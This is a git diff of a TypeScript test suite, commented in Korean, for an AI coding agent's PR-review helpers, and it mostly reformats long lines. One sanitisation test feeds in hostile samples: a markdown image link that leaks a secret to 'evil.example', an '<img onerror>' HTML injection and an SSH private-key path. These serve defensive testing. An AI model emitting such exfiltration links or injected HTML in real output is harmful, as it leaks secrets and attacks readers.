@@ -2,7 +2,15 @@ import { describe, expect, test } from 'bun:test';
 
 import type { ReviewFinding, ReviewPass } from '../src/agent/coding-agent.ts';
 import type { PrReviewFindingView } from '../src/api/agent.ts';
-import { COMMENT_MAX, judgeReview, markDisposition, repeatsRebutted, reviewCommentBody, sameFinding, summaryOverlap } from '../src/issue/review.ts';
+import {
+  COMMENT_MAX,
+  judgeReview,
+  markDisposition,
+  repeatsRebutted,
+  reviewCommentBody,
+  sameFinding,
+  summaryOverlap,
+} from '../src/issue/review.ts';
 
 /** PR 리뷰의 순수 함수: 판정(`judgeReview`) · 같은 지적 판별(`sameFinding`) · PR 코멘트 글. */
 
@@ -34,19 +42,37 @@ describe('리뷰 판정(judgeReview)', () => {
     const fail = judgeReview([pass()], RANGE);
     expect(fail).toMatchObject({ verdict: 'fail', engine: 'code-review', ranOk: true, why: null, important: 1 });
     expect(fail.findings).toEqual([
-      { source: 'code-review', file: 'src/stats.js', line: 10, severity: 'important', summary: 'mean 이 배열 끝을 하나 넘겨 읽는다', scenario: 'mean([1,2,3]) 이 NaN', inRange: true, disposition: null },
+      {
+        source: 'code-review',
+        file: 'src/stats.js',
+        line: 10,
+        severity: 'important',
+        summary: 'mean 이 배열 끝을 하나 넘겨 읽는다',
+        scenario: 'mean([1,2,3]) 이 NaN',
+        inRange: true,
+        disposition: null,
+      },
     ]);
-    const ok = judgeReview([pass({ findings: [finding({ severity: 'nit' }), finding({ severity: 'pre_existing', file: 'src/util.js' })] })], RANGE);
+    const ok = judgeReview(
+      [pass({ findings: [finding({ severity: 'nit' }), finding({ severity: 'pre_existing', file: 'src/util.js' })] })],
+      RANGE,
+    );
     expect(ok).toMatchObject({ verdict: 'pass', important: 0, why: null });
     expect(judgeReview([pass({ findings: [], raw: '(none)' })], RANGE)).toMatchObject({ verdict: 'pass', findings: [], raw: '(none)' });
   });
 
   test('범위 밖 파일의 지적은 세지 않는다 — 덧붙임에 건수를 남긴다', () => {
-    const j = judgeReview([pass({ findings: [finding({ file: 'src/median.js' }), finding({ file: '/Users/me/.claude/CLAUDE.md', severity: 'nit' })] })], RANGE);
+    const j = judgeReview(
+      [pass({ findings: [finding({ file: 'src/median.js' }), finding({ file: '/Users/me/.claude/CLAUDE.md', severity: 'nit' })] })],
+      RANGE,
+    );
     expect(j).toMatchObject({ verdict: 'pass', important: 0, why: '범위 밖 지적 2건(세지 않음)' });
     expect(j.findings.map((f) => f.inRange)).toEqual([false, false]);
     // 범위 안 important 가 함께 있으면 그것만 센다
-    expect(judgeReview([pass({ findings: [finding(), finding({ file: 'src/median.js' })] })], RANGE)).toMatchObject({ verdict: 'fail', important: 1 });
+    expect(judgeReview([pass({ findings: [finding(), finding({ file: 'src/median.js' })] })], RANGE)).toMatchObject({
+      verdict: 'fail',
+      important: 1,
+    });
   });
 
   test('경로는 `./`·`\\` 를 맞춰 견준다', () => {
@@ -66,9 +92,15 @@ describe('리뷰 판정(judgeReview)', () => {
       expect(j.findings[0]).toMatchObject({ file: file.includes('util') ? 'src/util.js' : 'stats.js', inRange: true });
     }
     // 그대로 맞는 것이 먼저다 — `b/` 폴더의 파일이 범위에 있으면 그 파일
-    expect(judgeReview([pass({ findings: [finding({ file: 'b/stats.js' })] })], ['stats.js', 'b/stats.js']).findings[0]).toMatchObject({ file: 'b/stats.js', inRange: true });
+    expect(judgeReview([pass({ findings: [finding({ file: 'b/stats.js' })] })], ['stats.js', 'b/stats.js']).findings[0]).toMatchObject({
+      file: 'b/stats.js',
+      inRange: true,
+    });
     // 벗겨도 범위에 없으면 범위 밖 그대로(경로도 그대로 적는다)
-    const out = judgeReview([pass({ findings: [finding({ file: 'b/median.js' }), finding({ file: '/etc/hosts' }), finding({ file: 'c/stats.js' })] })], range);
+    const out = judgeReview(
+      [pass({ findings: [finding({ file: 'b/median.js' }), finding({ file: '/etc/hosts' }), finding({ file: 'c/stats.js' })] })],
+      range,
+    );
     expect(out).toMatchObject({ verdict: 'pass', important: 0, why: '범위 밖 지적 3건(세지 않음)' });
     expect(out.findings.map((f) => f.file)).toEqual(['b/median.js', '/etc/hosts', 'c/stats.js']);
   });
@@ -80,10 +112,21 @@ describe('리뷰 판정(judgeReview)', () => {
       why: '리뷰가 이 PR 범위의 diff 를 읽지 않았습니다',
     });
     // 돌기는 했는데 원문을 읽지 못함
-    expect(judgeReview([pass({ findings: null, raw: '횡설수설' })], RANGE)).toMatchObject({ verdict: 'none', ranOk: false, why: '리뷰 결과를 읽지 못했습니다', raw: '횡설수설' });
+    expect(judgeReview([pass({ findings: null, raw: '횡설수설' })], RANGE)).toMatchObject({
+      verdict: 'none',
+      ranOk: false,
+      why: '리뷰 결과를 읽지 못했습니다',
+      raw: '횡설수설',
+    });
     // ran=false 인데 지적이 실려 와도 통과·실패로 읽지 않는다
     expect(judgeReview([pass({ ran: false, why: null, findings: [] })], RANGE)).toMatchObject({ verdict: 'none', ranOk: false });
-    expect(judgeReview([], RANGE)).toMatchObject({ verdict: 'none', ranOk: false, why: '리뷰 결과가 없습니다', engine: 'code-review', raw: null });
+    expect(judgeReview([], RANGE)).toMatchObject({
+      verdict: 'none',
+      ranOk: false,
+      why: '리뷰 결과가 없습니다',
+      engine: 'code-review',
+      raw: null,
+    });
   });
 
   test('규칙 차례: 지적을 함께 세고, 온전하지 않거나 빠졌으면 판정 없음', () => {
@@ -92,13 +135,18 @@ describe('리뷰 판정(judgeReview)', () => {
     expect(j).toMatchObject({ verdict: 'fail', engine: 'builtin', important: 1 });
     expect(j.findings[0]).toMatchObject({ source: 'rules', file: 'src/util.js' });
     expect(j.raw).toBe('src/stats.js:10 — important — mean 이 배열 끝을 하나 넘겨 읽는다\n\n--- rules ---\n[]');
-    expect(judgeReview([pass({ findings: [] }), pass({ engine: 'rules', ran: false, why: '시간 초과', findings: null })], RANGE)).toMatchObject({
+    expect(
+      judgeReview([pass({ findings: [] }), pass({ engine: 'rules', ran: false, why: '시간 초과', findings: null })], RANGE),
+    ).toMatchObject({
       verdict: 'none',
       ranOk: false,
       why: '규칙 검토가 온전하지 않음: 시간 초과',
     });
     // 규칙을 줬는데 규칙 차례가 돌아오지 않았다
-    expect(judgeReview([pass({ findings: [] })], RANGE, { rulesExpected: true })).toMatchObject({ verdict: 'none', why: '규칙 검토가 온전하지 않음' });
+    expect(judgeReview([pass({ findings: [] })], RANGE, { rulesExpected: true })).toMatchObject({
+      verdict: 'none',
+      why: '규칙 검토가 온전하지 않음',
+    });
     // 규칙이 없으면 주 차례만으로 판정한다
     expect(judgeReview([pass({ findings: [] })], RANGE, { rulesExpected: false })).toMatchObject({ verdict: 'pass' });
   });
@@ -111,12 +159,19 @@ describe('리뷰 판정(judgeReview)', () => {
       why: '범위 밖 지적 4건이 출력 상한을 채움 — 범위 안 지적이 밀려났을 수 있음',
     });
     // 상한에 닿았어도 모두 범위 안이면 그대로 판정한다
-    expect(judgeReview([pass({ findings: [finding(), finding({ line: 30 }), finding({ line: 50 }), finding({ line: 70 })], capped: true })], RANGE)).toMatchObject({ verdict: 'fail', important: 4 });
+    expect(
+      judgeReview(
+        [pass({ findings: [finding(), finding({ line: 30 }), finding({ line: 50 }), finding({ line: 70 })], capped: true })],
+        RANGE,
+      ),
+    ).toMatchObject({ verdict: 'fail', important: 4 });
     // 범위 밖이 있어도 상한에 닿지 않았으면 세지 않을 뿐이다
     expect(judgeReview([pass({ findings: outside.slice(0, 2) })], RANGE)).toMatchObject({ verdict: 'pass' });
     // 규칙 차례가 상한에 닿았을 때는 그 차례의 범위 밖 지적만 본다
     const rules = pass({ engine: 'rules', findings: [finding({ file: 'src/util.js', severity: 'nit' })], capped: true });
-    expect(judgeReview([pass({ findings: outside.slice(0, 1) }), rules], RANGE, { rulesExpected: true })).toMatchObject({ verdict: 'pass' });
+    expect(judgeReview([pass({ findings: outside.slice(0, 1) }), rules], RANGE, { rulesExpected: true })).toMatchObject({
+      verdict: 'pass',
+    });
   });
 
   test('터무니없이 많거나 긴 결과는 잘라 받는다(기록·세션 상세가 커지지 않게)', () => {
@@ -131,8 +186,14 @@ describe('리뷰 판정(judgeReview)', () => {
 
   test('권한 거부·도구 오류는 판정을 무르지 않고 덧붙임에만 남는다(둘을 따로 적는다)', () => {
     expect(judgeReview([pass({ findings: [], denials: 1 })], RANGE)).toMatchObject({ verdict: 'pass', ranOk: true, why: '권한 거부 1건' });
-    expect(judgeReview([pass({ findings: [], toolErrors: 1 })], RANGE)).toMatchObject({ verdict: 'pass', ranOk: true, why: '도구 오류 1건' });
-    expect(judgeReview([pass({ findings: [finding({ file: 'x.js' })], denials: 2, toolErrors: 1 })], RANGE).why).toBe('범위 밖 지적 1건(세지 않음) · 권한 거부 2건 · 도구 오류 1건');
+    expect(judgeReview([pass({ findings: [], toolErrors: 1 })], RANGE)).toMatchObject({
+      verdict: 'pass',
+      ranOk: true,
+      why: '도구 오류 1건',
+    });
+    expect(judgeReview([pass({ findings: [finding({ file: 'x.js' })], denials: 2, toolErrors: 1 })], RANGE).why).toBe(
+      '범위 밖 지적 1건(세지 않음) · 권한 거부 2건 · 도구 오류 1건',
+    );
   });
 });
 
@@ -209,14 +270,27 @@ describe('반박한 지적의 반복 · 처리 적기', () => {
 });
 
 describe('PR 리뷰 코멘트', () => {
-  const base = { round: 2, headSha: 'abc1234'.padEnd(40, '0'), engine: 'code-review' as const, level: 'low', agentName: 'dev-agent', roots: ['/Users/me', '/Users/me/work/acme__shop__wt/issue-1'] };
+  const base = {
+    round: 2,
+    headSha: 'abc1234'.padEnd(40, '0'),
+    engine: 'code-review' as const,
+    level: 'low',
+    agentName: 'dev-agent',
+    roots: ['/Users/me', '/Users/me/work/acme__shop__wt/issue-1'],
+  };
 
   test('머리·판정·표 — 요약은 첫 문장만, 시나리오·원문은 싣지 않는다', () => {
     const body = reviewCommentBody({
       ...base,
       verdict: 'fail',
       why: null,
-      findings: [view({ summary: 'mean 이 배열 끝을 하나 넘겨 읽는다. 조건을 i < xs.length 로 바꾸세요.', scenario: 'mean([1,2,3]) 이 NaN — 비밀 시나리오' }), view({ severity: 'nit', file: 'src/util.js', line: null, summary: '이름이 모호하다' })],
+      findings: [
+        view({
+          summary: 'mean 이 배열 끝을 하나 넘겨 읽는다. 조건을 i < xs.length 로 바꾸세요.',
+          scenario: 'mean([1,2,3]) 이 NaN — 비밀 시나리오',
+        }),
+        view({ severity: 'nit', file: 'src/util.js', line: null, summary: '이름이 모호하다' }),
+      ],
     });
     expect(body.split('\n')[0]).toBe('🤖 **Dev Agent 리뷰 2회차** · `abc1234` · code-review/low');
     expect(body).toContain('**판정: 지적 1건**');
@@ -229,7 +303,15 @@ describe('PR 리뷰 코멘트', () => {
   });
 
   test('통과·판정 없음, 덧붙임, 규칙 차례 표시, 범위 밖은 요약 없이', () => {
-    const passed = reviewCommentBody({ ...base, verdict: 'pass', why: '범위 밖 지적 1건(세지 않음)', findings: [view({ inRange: false, file: 'lib/median.js', summary: '범위 밖의 긴 설명 @someone' }), view({ source: 'rules', severity: 'nit' })] });
+    const passed = reviewCommentBody({
+      ...base,
+      verdict: 'pass',
+      why: '범위 밖 지적 1건(세지 않음)',
+      findings: [
+        view({ inRange: false, file: 'lib/median.js', summary: '범위 밖의 긴 설명 @someone' }),
+        view({ source: 'rules', severity: 'nit' }),
+      ],
+    });
     expect(passed).toContain('**판정: 통과**');
     expect(passed).toContain('_범위 밖 지적 1건(세지 않음)_');
     expect(passed).toContain('| `src/stats.js:10` | nit (규칙) | mean 이 배열 끝을 하나 넘겨 읽는다 |');
@@ -240,7 +322,9 @@ describe('PR 리뷰 코멘트', () => {
     const none = reviewCommentBody({ ...base, verdict: 'none', why: '리뷰가 이 PR 범위의 diff 를 읽지 않았습니다', findings: [] });
     expect(none).toContain('**판정 없음** — 리뷰가 이 PR 범위의 diff 를 읽지 않았습니다. 사람이 확인해 주세요.');
     expect(none).not.toContain('| 파일:줄');
-    expect(reviewCommentBody({ ...base, verdict: 'none', why: null, findings: [] })).toContain('**판정 없음** — 리뷰가 온전히 돌지 않았습니다.');
+    expect(reviewCommentBody({ ...base, verdict: 'none', why: null, findings: [] })).toContain(
+      '**판정 없음** — 리뷰가 온전히 돌지 않았습니다.',
+    );
   });
 
   test('모델이 쓴 글을 무른다: 멘션·이슈 참조·그림·링크·표 구분·HTML·절대 경로', () => {
@@ -250,7 +334,11 @@ describe('PR 리뷰 코멘트', () => {
       why: null,
       findings: [
         view({ summary: '@octocat 이 만든 #123 의 버그 ![x](https://evil.example/leak?q=secret) | 표를 깬다 <img src=x onerror=1>' }),
-        view({ file: '/Users/me/work/acme__shop__wt/issue-1/src/a|b.js', line: 3, summary: '경로 /Users/me/.ssh/id_rsa 를 읽는다\n둘째 줄 [링크](http://x.example/a)' }),
+        view({
+          file: '/Users/me/work/acme__shop__wt/issue-1/src/a|b.js',
+          line: 3,
+          summary: '경로 /Users/me/.ssh/id_rsa 를 읽는다\n둘째 줄 [링크](http://x.example/a)',
+        }),
       ],
     });
     expect(body).not.toContain('@octocat');
